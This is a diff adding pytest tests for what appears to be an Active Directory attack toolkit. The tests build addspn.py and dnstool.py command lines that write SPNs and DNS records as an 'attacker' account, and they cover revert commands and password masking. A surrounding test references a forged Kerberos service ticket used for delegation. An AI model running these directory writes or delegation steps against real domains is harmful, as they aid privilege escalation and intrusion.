@@ -407,3 +407,77 @@ def test_the_runner_hands_the_ticket_to_a_request_job(settings, monkeypatch):
     assert seen["placed"] == _b64.b64decode(CCACHE)
     assert _b64.b64decode(state["delegation"]["ccache_b64"]) == b"\x05\x04forged-service-ticket"
     assert state["delegation"]["spn"] == "cifs/pc01.corp.example" and state["delegation"]["success"]
+
+
+# -- addspn / dnstool: directory writes with a revert (left-open tracking) ----------------------
+
+def _addspn(**over):
+    base = dict(operation=O.addspn, delegate_to="WEBSVC", spn="http/web01.corp.example", **_creds())
+    base.update(over)
+    return dg.DelegationRequest(**base)
+
+
+def _dnstool(**over):
+    base = dict(operation=O.dnstool, record_fqdn="web01.corp.example", record_ip="10.0.0.9", **_creds())
+    base.update(over)
+    return dg.DelegationRequest(**base)
+
+
+def test_addspn_argv_and_its_revert_remove_exactly_that_spn():
+    argv = dg.build_argv(_addspn())
+    assert argv == ["addspn.py", "-u", "corp.example\\attacker", "-p",
+                    "aad3b435b51404eeaad3b435b51404ee:00000000000000000000000000000000",
+                    "-t", "WEBSVC", "-s", "http/web01.corp.example", "10.0.0.1"]
+    revert = dg.build_write_revert_argv(_addspn())
+    assert revert[-2:] == ["-r", "10.0.0.1"]
+    assert "addspn.py" == dg.BINARY[O.addspn]
+    record = dg.write_change_record(_addspn())
+    assert record["kind"] == "spn" and record["object"] == "WEBSVC"
+    assert record["value"] == "http/web01.corp.example" and " -r " in record["revert_hint"]
+
+
+def test_addspn_password_is_masked_everywhere():
+    req = _addspn(nt_hash=None, password="Attack-Pw-1")
+    assert "Attack-Pw-1" not in dg.render_command(req)
+    assert "********" in dg.render_command(req)
+    assert all("Attack-Pw-1" not in part for part in dg.build_argv(req, mask=True))
+
+
+def test_dnstool_argv_and_revert_deletes_the_record():
+    argv = dg.build_argv(_dnstool())
+    assert argv == ["dnstool.py", "-u", "corp.example\\attacker", "-p",
+                    "aad3b435b51404eeaad3b435b51404ee:00000000000000000000000000000000",
+                    "-r", "web01.corp.example", "-a", "add", "-d", "10.0.0.9", "10.0.0.1"]
+    _revert = dg.build_write_revert_argv(_dnstool())
+    assert _revert[_revert.index("-a") + 1] == "ldapdelete"
+    record = dg.write_change_record(_dnstool())
+    assert record["kind"] == "dns" and record["object"] == "web01.corp.example"
+    assert "ldapdelete" in record["revert_hint"]
+
+
+def test_dnstool_takes_a_password_an_nt_hash_or_an_aes_key():
+    req = _dnstool(nt_hash=None, aes_key="cd" * 32)
+    argv = dg.build_argv(req)
+    assert argv[argv.index("-aesKey") + 1] == "cd" * 32 and "-p" not in argv
+    assert "cd" * 32 not in dg.render_command(req)
+
+
+def test_what_the_new_writes_refuse():
+    for over in ({"delegate_to": None}, {"spn": None}, {"aes_key": "cd" * 32, "nt_hash": None},
+                 {"use_ccache": True, "nt_hash": None},
+                 {"record_fqdn": "web01.corp.example"}):
+        with pytest.raises(ValidationError):
+            _addspn(**over)
+    for over in ({"record_fqdn": None}, {"record_ip": None}, {"spn": "http/web01"},
+                 {"delegate_to": "WEBSVC"}):
+        with pytest.raises(ValidationError):
+            _dnstool(**over)
+    with pytest.raises(ValidationError):
+        _dnstool(record_ip="not-an-ip")
+    with pytest.raises(ValidationError):       # keep belongs to the writes, and rbcd_remove is not one
+        dg.DelegationRequest(operation=O.rbcd_remove, delegate_from="A$", delegate_to="V$", keep=True, **_creds())
+
+
+def test_parse_write_reads_the_error_line():
+    assert dg.parse_write("SPN added\n")["error"] is None
+    assert "insufficient access" in dg.parse_write("[-] insufficient access rights\n")["error"]
